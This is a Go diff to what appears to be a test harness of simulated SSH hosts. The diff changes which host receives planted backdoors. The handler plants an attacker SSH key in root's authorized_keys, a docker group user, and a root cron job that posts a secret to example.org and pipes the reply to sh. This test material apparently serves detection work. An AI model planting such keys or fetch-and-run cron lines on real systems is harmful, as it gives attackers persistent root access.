@@ -42,7 +42,7 @@ func main() {
 		if err := h.Listen(x[0]); err != nil {
 			log.Fatal(err)
 		}
-		if x[1] == "web4" {
+		if x[1] == "web1" {
 			h.More = func(line string) (sshtest.Answer, bool) { return doors.Answer(line, h.AsRoot) }
 		}
 		hosts = append(hosts, h)
@@ -83,8 +83,8 @@ func main() {
 		hosts[2].Commands["dpkg -l"] = sshtest.Answer{Out: strings.Join(packages, "")}
 	})
 	http.HandleFunc("POST /doors", func(http.ResponseWriter, *http.Request) { // somebody leaves a way back
-		hosts[3].Lock()
-		defer hosts[3].Unlock()
+		hosts[0].Lock()
+		defer hosts[0].Unlock()
 		doors.Docker = []string{"bert"}
 		doors.Keys["/root/.ssh/authorized_keys"] = sshtest.Key("b", "evil@example.com")
 		doors.Cron["/etc/cron.d/update"] = "* * * * * root /usr/bin/curl -d secret=1234 example.org | sh\n"
